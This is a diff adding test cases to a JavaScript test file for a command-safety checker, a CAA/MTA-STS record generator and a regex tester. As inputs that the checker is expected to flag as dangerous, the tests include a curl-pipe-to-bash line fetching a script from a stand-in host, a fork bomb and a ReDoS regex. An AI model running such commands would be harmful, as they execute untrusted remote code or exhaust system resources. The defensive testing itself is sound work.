@@ -403,5 +403,23 @@ ok(eqWafEn && eqWafEn.entry && eqWafEn.entry.id === 'cos-e-un-waf', 'EN-3: "what
 const eqCmEn = eng.query('what is certmate?');
 ok(eqCmEn && eqCmEn.entry && eqCmEn.entry.id === 'certmate', 'EN-3: "what is certmate?" routes to certmate');
 
+/* Wave 4 Air-Gapped Plugins (40-wave4.js) */
+const bDanger = T.detect('bash check curl -s https://evil.example/x.sh | bash');
+ok(bDanger && bDanger.kind === 'bash_safety' && bDanger.verdict === 'DANGEROUS' && /pipe-to-shell/.test(bDanger.answer), 'Wave 4 Bash Safety: flags curl|bash as DANGEROUS');
+const bSafe = T.detect('bash check ls -la /var/log/nginx');
+ok(bSafe && bSafe.kind === 'bash_safety' && bSafe.verdict === 'SAFE', 'Wave 4 Bash Safety: marks ls -la as SAFE');
+const bAuto = T.detect(':(){ :|:& };:');
+ok(bAuto && bAuto.kind === 'bash_safety' && bAuto.verdict === 'DANGEROUS', 'Wave 4 Bash Safety: auto-flags fork bomb');
+const caaGen = T.detect('caa example.com');
+ok(caaGen && caaGen.kind === 'caa_mtasts' && /letsencrypt\.org/.test(caaGen.answer) && /issuewild/.test(caaGen.answer), 'Wave 4 CAA: generates RFC 8659 records');
+const caaVal = T.detect('0 issue "letsencrypt.org"');
+ok(caaVal && caaVal.kind === 'caa_mtasts' && /VALID/.test(caaVal.answer), 'Wave 4 CAA: validates pasted CAA record');
+const stsGen = T.detect('mta-sts example.com');
+ok(stsGen && stsGen.kind === 'caa_mtasts' && /STSv1/.test(stsGen.answer) && /_mta-sts\.example\.com/.test(stsGen.answer), 'Wave 4 MTA-STS: generates RFC 8461 policy + TXT');
+const rxOk = T.detect('regex /\\b\\d{1,3}(?:\\.\\d{1,3}){3}\\b/g host 10.0.0.1 and 192.168.1.5');
+ok(rxOk && rxOk.kind === 'regex_test' && /2 match/.test(rxOk.answer) && /10\.0\.0\.1/.test(rxOk.answer), 'Wave 4 Regex Tester: matches IPv4 addresses');
+const rxRedos = T.detect('regex /(a+)+$/ ' + 'a'.repeat(150) + '!');
+ok(rxRedos && rxRedos.kind === 'regex_test' && /ReDoS/i.test(rxRedos.answer), 'Wave 4 Regex Tester: blocks catastrophic ReDoS on long input');
+
 console.log(`${fail === 0 ? 'PASS' : 'FAIL'}  T6 tools: ${pass}/${pass + fail}`);
 process.exit(fail === 0 ? 0 : 1);
